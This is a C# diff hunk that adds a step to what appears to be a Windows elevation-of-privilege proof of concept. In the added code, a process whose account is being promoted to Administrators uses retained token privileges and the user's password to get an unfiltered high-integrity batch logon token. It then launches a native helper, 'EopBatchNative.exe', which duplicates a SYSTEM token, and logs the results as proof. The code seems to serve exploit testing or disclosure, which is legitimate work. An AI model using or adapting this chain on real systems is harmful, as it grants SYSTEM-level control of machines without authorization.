@@ -307,6 +307,50 @@ internal static class Client
         Emit($"INSTALL_SERVICE ok={installOk}/5 proofSid18={installSys}/5 proofAdminRole={installAdmin}/5 svc={svcName} status={svcStatus.Replace("\r", " ").Replace("\n", " ")}");
         Emit($"PROOF_SERVICE sample={proof.Replace("\r", " ").Replace("\n", " | ")}");
         Emit($"EVIDENCE adminReadDetail={adminReadDetail} aclDetail={aclDetail} persistDetail={persistDetail} promoteDetail={promoteDetail} svcDetail={svcDetail}");
+
+        // R3: this same pre-promotion process keeps its non-admin token (with the
+        // broker-granted SeAssignPrimaryToken/SeIncreaseQuota) while the account
+        // is added to Administrators. It can therefore obtain an unfiltered
+        // High-IL batch token of the now-admin account and launch the native
+        // helper under it; the helper then duplicates a SYSTEM token.
+        string tag = _train + "-mainadmin";
+        string bdetail = Native.ProbeBatchToken(Environment.UserName, _password);
+        Emit($"MAIN_BATCHTOKEN {bdetail}");
+        string helperExe = Path.Combine(_root, "bin", "EopBatchNative.exe");
+        Emit($"MAIN_HELPER exists={File.Exists(helperExe)} path={helperExe}");
+        if (File.Exists(helperExe))
+        {
+            bool hok = Native.StartBatchLogonProcess(Environment.UserName, _password, helperExe, tag, 60000, out int hpid, out string hdetail);
+            Emit($"MAIN_HELPER_LAUNCH ok={hok} pid={hpid} detail={hdetail}");
+            if (hpid > 0)
+            {
+                try
+                {
+                    using var tk = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo("taskkill.exe",
+                        "/F /T /PID " + hpid) { CreateNoWindow = true, UseShellExecute = false, RedirectStandardOutput = true, RedirectStandardError = true });
+                    if (tk != null) tk.WaitForExit(5000);
+                }
+                catch { }
+            }
+            string nb = Path.Combine(_root, "out", $"native-batch-{tag}.txt");
+            string ns = Path.Combine(_root, "out", $"native-sys-{tag}.txt");
+            if (File.Exists(nb))
+            {
+                foreach (string line in File.ReadAllLines(nb)) Emit("MAIN_NATIVE_BATCH " + line);
+            }
+            else
+            {
+                Emit("MAIN_NATIVE_BATCH_MISSING " + nb);
+            }
+            if (File.Exists(ns))
+            {
+                foreach (string line in File.ReadAllLines(ns)) Emit("MAIN_NATIVE_SYS " + line);
+            }
+            else
+            {
+                Emit("MAIN_NATIVE_SYS_MISSING " + ns);
+            }
+        }
     }
 
     private static void RunShape(StreamWriter w, StreamReader r, string selfSid, string suffix, int rounds)
